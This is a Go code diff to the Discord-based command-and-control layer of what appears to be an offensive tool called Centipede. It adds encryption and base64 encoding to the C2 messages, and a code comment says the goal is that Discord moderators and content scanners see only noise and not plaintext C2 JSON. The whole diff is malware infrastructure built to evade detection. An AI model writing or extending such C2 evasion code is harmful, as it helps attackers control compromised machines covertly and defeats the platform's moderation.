@@ -1,12 +1,14 @@
 package c2
 
 import (
+	"encoding/base64"
 	"encoding/json"
 	"fmt"
 	"sync"
 	"time"
 
 	"github.com/bwmarrin/discordgo"
+	"github.com/saviorSEC/Centipede/internal/common"
 )
 
 type DiscordLayer struct {
@@ -47,6 +49,23 @@ func (d *DiscordLayer) Connect() error {
 			return
 		}
 
+		// Try decrypting (encrypted mode)
+		key := common.Hash([]byte(d.token))
+		raw, err := base64.StdEncoding.DecodeString(m.Content)
+		if err == nil {
+			if pt, err := common.Decrypt(raw, key); err == nil {
+				var msg Message
+				if json.Unmarshal(pt, &msg) == nil {
+					select {
+					case d.recvCh <- &msg:
+					default:
+					}
+					return
+				}
+			}
+		}
+
+		// Fallback: plaintext JSON (backward compat)
 		var msg Message
 		if err := json.Unmarshal([]byte(m.Content), &msg); err != nil {
 			return
@@ -77,7 +96,17 @@ func (d *DiscordLayer) Send(msg *Message) error {
 	}
 
 	data, _ := json.Marshal(msg)
-	_, err := d.session.ChannelMessageSend(d.channelID, string(data))
+
+	// Encrypt payload so Discord moderators and content scanners
+	// only see base64 noise, not plaintext C2 JSON.
+	key := common.Hash([]byte(d.token))
+	enc, err := common.Encrypt(data, key)
+	if err != nil {
+		return err
+	}
+	content := base64.StdEncoding.EncodeToString(enc)
+
+	_, err = d.session.ChannelMessageSend(d.channelID, content)
 	if err != nil {
 		d.connected = false
 		return err
